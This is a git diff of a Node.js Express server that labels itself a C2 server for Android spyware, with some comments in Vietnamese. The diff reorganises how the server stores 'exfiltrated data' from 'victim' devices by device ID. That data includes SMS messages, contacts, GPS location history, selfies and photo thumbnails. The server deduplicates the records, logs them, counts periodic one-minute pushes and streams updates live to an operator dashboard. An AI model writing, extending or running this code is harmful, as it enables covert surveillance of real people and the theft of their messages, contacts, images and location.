@@ -21,8 +21,16 @@ app.use(express.urlencoded({ extended: true, limit: '60mb' }));
 // Static files for web dashboard
 app.use(express.static(path.join(__dirname, 'public')));
 
-// In-memory data store for demonstration
-let harvestRecords = [];
+// In-memory data store organized by DEVICE (victim machine)
+const devices = new Map();
+
+function getDevicesList() {
+  return Array.from(devices.values()).sort((a, b) => {
+    const timeA = new Date(a.lastSeen).getTime();
+    const timeB = new Date(b.lastSeen).getTime();
+    return timeB - timeA;
+  });
+}
 
 // Helper to get local network IP addresses
 function getLocalIps() {
@@ -43,57 +51,218 @@ app.get('/api/status', (req, res) => {
   res.json({
     status: 'online',
     timestamp: new Date().toISOString(),
-    totalVictims: harvestRecords.length,
+    totalDevices: devices.size,
+    totalVictims: devices.size,
     localIps: getLocalIps(),
     port: PORT
   });
 });
 
-app.get('/api/harvests', (req, res) => {
+app.get('/api/devices', (req, res) => {
+  const list = getDevicesList();
   res.json({
-    count: harvestRecords.length,
-    records: harvestRecords
+    count: list.length,
+    devices: list
+  });
+});
+
+app.get('/api/devices/:id', (req, res) => {
+  const device = devices.get(req.params.id);
+  if (!device) {
+    return res.status(404).json({ success: false, message: 'Device not found' });
+  }
+  res.json({ success: true, device });
+});
+
+app.delete('/api/devices/:id', (req, res) => {
+  const deleted = devices.delete(req.params.id);
+  if (deleted) {
+    io.emit('device_deleted', { deviceId: req.params.id });
+    res.json({ success: true, message: 'Device deleted' });
+  } else {
+    res.status(404).json({ success: false, message: 'Device not found' });
+  }
+});
+
+// Backward-compatible endpoint for existing consumers
+app.get('/api/harvests', (req, res) => {
+  const list = getDevicesList();
+  res.json({
+    count: list.length,
+    records: list
   });
 });
 
 app.post('/api/harvest', (req, res) => {
   try {
-    const payload = req.body;
-    const record = {
-      id: payload.id || `target-${Date.now()}`,
-      receivedAt: new Date().toISOString(),
-      deviceModel: payload.deviceModel || 'Unknown Android Device',
-      contacts: Array.isArray(payload.contacts) ? payload.contacts : [],
-      location: payload.location || null,
-      selfie: payload.selfie || null, // Base64
-      photoCount: payload.photoCount || 0,
-      recentPhotos: Array.isArray(payload.recentPhotos) ? payload.recentPhotos : [],
-      sms: Array.isArray(payload.sms) ? payload.sms : [],
-      raw: payload
-    };
+    const payload = req.body || {};
+    const now = new Date().toISOString();
 
-    // Prepend to list
-    harvestRecords.unshift(record);
+    // Xác định deviceId duy nhất cho máy
+    const deviceId = (payload.deviceId && String(payload.deviceId).trim())
+      ? String(payload.deviceId).trim()
+      : (payload.id || `dev-${(payload.deviceModel || 'unknown').replace(/\s+/g, '_')}`);
 
-    // Limit memory store to last 50 captures
-    if (harvestRecords.length > 50) {
-      harvestRecords = harvestRecords.slice(0, 50);
+    let device = devices.get(deviceId);
+    let isNewDevice = false;
+
+    if (!device) {
+      isNewDevice = true;
+      device = {
+        id: deviceId,
+        deviceId: deviceId,
+        deviceModel: payload.deviceModel || 'Unknown Android Device',
+        firstSeen: now,
+        lastSeen: now,
+        pushCount: 0,
+        location: null,
+        locationHistory: [],
+        selfie: null,
+        photoCount: 0,
+        recentPhotos: [],
+        sms: [],
+        contacts: [],
+        pushHistory: []
+      };
+      devices.set(deviceId, device);
     }
 
-    console.log(`[ALERT] 🚨 Received exfiltrated data from target: ${record.id} (${record.deviceModel})`);
-    console.log(`       - Contacts: ${record.contacts.length}`);
-    console.log(`       - Location: ${record.location ? `${record.location.lat}, ${record.location.lng}` : 'None'}`);
-    console.log(`       - SMS: ${record.sms.length}`);
-    console.log(`       - Selfie Captured: ${record.selfie ? 'YES' : 'NO'}`);
-    console.log(`       - Photos Count: ${record.photoCount} (Thumbs: ${record.recentPhotos.length})`);
+    // Cập nhật thông tin cơ bản
+    device.lastSeen = now;
+    device.pushCount += 1;
+    if (payload.deviceModel && payload.deviceModel !== 'Unknown Android Device') {
+      device.deviceModel = payload.deviceModel;
+    }
 
-    // Broadcast in real-time to all connected Web Dashboards
-    io.emit('new_harvest', record);
+    // 1. Cập nhật vị trí GPS
+    if (payload.location && payload.location.lat != null && payload.location.lng != null) {
+      device.location = payload.location;
+      const lastLoc = device.locationHistory[0];
+      if (!lastLoc || lastLoc.lat !== payload.location.lat || lastLoc.lng !== payload.location.lng) {
+        device.locationHistory.unshift({
+          lat: payload.location.lat,
+          lng: payload.location.lng,
+          timestamp: now
+        });
+        if (device.locationHistory.length > 50) {
+          device.locationHistory = device.locationHistory.slice(0, 50);
+        }
+      }
+    }
+
+    // 2. Cập nhật Selfie (nếu lần này có gửi selfie thì cập nhật, nếu null thì giữ selfie cũ)
+    if (payload.selfie) {
+      device.selfie = payload.selfie;
+    }
+
+    // 3. Cập nhật tổng số ảnh trên máy
+    if (typeof payload.photoCount === 'number' && payload.photoCount > 0) {
+      device.photoCount = payload.photoCount;
+    }
+
+    // 4. Merge recentPhotos (Deduplicate theo id)
+    let newPhotosCount = 0;
+    if (Array.isArray(payload.recentPhotos)) {
+      const existingIds = new Set(device.recentPhotos.map(p => p.id || p.thumb));
+      for (const p of payload.recentPhotos) {
+        if (!p) continue;
+        const key = p.id || p.thumb;
+        if (key && !existingIds.has(key)) {
+          device.recentPhotos.unshift(p);
+          existingIds.add(key);
+          newPhotosCount++;
+        }
+      }
+      // Giới hạn 60 ảnh thumbnail cho mỗi máy
+      if (device.recentPhotos.length > 60) {
+        device.recentPhotos = device.recentPhotos.slice(0, 60);
+      }
+    }
+
+    // 5. Merge SMS (Deduplicate theo id hoặc address + date + body)
+    let newSmsCount = 0;
+    if (Array.isArray(payload.sms)) {
+      const existingKeys = new Set(device.sms.map(s => s.id || `${s.address}_${s.date}_${s.body}`));
+      for (const s of payload.sms) {
+        if (!s) continue;
+        const key = s.id || `${s.address}_${s.date}_${s.body}`;
+        if (!existingKeys.has(key)) {
+          device.sms.unshift(s);
+          existingKeys.add(key);
+          newSmsCount++;
+        }
+      }
+      // Sắp xếp lại SMS theo date mới nhất
+      device.sms.sort((a, b) => {
+        const da = a.date ? new Date(a.date).getTime() : 0;
+        const db = b.date ? new Date(b.date).getTime() : 0;
+        return db - da;
+      });
+    }
+
+    // 6. Merge Contacts (Deduplicate theo id hoặc name + phone)
+    let newContactsCount = 0;
+    if (Array.isArray(payload.contacts)) {
+      const existingKeys = new Set(device.contacts.map(c => c.id || `${c.name}_${c.phone}`));
+      for (const c of payload.contacts) {
+        if (!c) continue;
+        const key = c.id || `${c.name}_${c.phone}`;
+        if (!existingKeys.has(key)) {
+          device.contacts.push(c);
+          existingKeys.add(key);
+          newContactsCount++;
+        }
+      }
+      device.contacts.sort((a, b) => (a.name || '').localeCompare(b.name || ''));
+    }
+
+    // 7. Lưu lại lịch sử lượt đẩy (Push history)
+    device.pushHistory.unshift({
+      receivedAt: now,
+      isPeriodic: !!payload.isPeriodic,
+      newSmsCount,
+      newPhotosCount,
+      newContactsCount,
+      hasLocation: !!(payload.location && payload.location.lat != null),
+      hasSelfie: !!payload.selfie
+    });
+    if (device.pushHistory.length > 30) {
+      device.pushHistory = device.pushHistory.slice(0, 30);
+    }
+
+    console.log(`[ALERT] 🚨 Received exfiltrated data from device: ${device.deviceId} (${device.deviceModel})`);
+    console.log(`       - Push #${device.pushCount} | Periodic: ${payload.isPeriodic ? 'YES (1m cron)' : 'NO (manual boost)'}`);
+    console.log(`       - New SMS: +${newSmsCount} (Total stored: ${device.sms.length})`);
+    console.log(`       - New Photos: +${newPhotosCount} (Total thumbs: ${device.recentPhotos.length}, Total in device: ${device.photoCount})`);
+    console.log(`       - New Contacts: +${newContactsCount} (Total stored: ${device.contacts.length})`);
+    console.log(`       - Selfie captured: ${payload.selfie ? 'YES' : 'NO'}`);
+    console.log(`       - Location: ${device.location ? `${device.location.lat}, ${device.location.lng}` : 'None'}`);
+
+    // Broadcast real-time tới tất cả Web Dashboard đang mở
+    const updateEvent = {
+      deviceId: device.deviceId,
+      device: device,
+      isNewDevice,
+      newItems: {
+        smsCount: newSmsCount,
+        photosCount: newPhotosCount,
+        contactsCount: newContactsCount
+      }
+    };
+
+    io.emit('device_updated', updateEvent);
+    io.emit('new_harvest', device); // backward compatibility
 
     res.status(200).json({
       success: true,
       message: 'Exfiltrated data received successfully by C2 server',
-      id: record.id
+      deviceId: device.deviceId,
+      pushCount: device.pushCount,
+      newItems: {
+        sms: newSmsCount,
+        photos: newPhotosCount,
+        contacts: newContactsCount
+      }
     });
   } catch (error) {
     console.error('[ERROR] Failed to process harvest payload:', error);
@@ -102,9 +271,9 @@ app.post('/api/harvest', (req, res) => {
 });
 
 app.post('/api/harvests/clear', (req, res) => {
-  harvestRecords = [];
+  devices.clear();
   io.emit('cleared');
-  console.log('[INFO] 🧹 All target harvest records have been wiped');
+  console.log('[INFO] 🧹 All target devices and harvest records have been wiped');
   res.json({ success: true, message: 'All data cleared' });
 });
 
@@ -112,9 +281,11 @@ app.post('/api/harvests/clear', (req, res) => {
 io.on('connection', (socket) => {
   console.log(`[SOCKET] Web Dashboard client connected: ${socket.id}`);
   
+  const list = getDevicesList();
   // Send current state to newly connected dashboard
   socket.emit('init', {
-    records: harvestRecords,
+    devices: list,
+    records: list, // backward compat
     localIps: getLocalIps(),
     port: PORT
   });
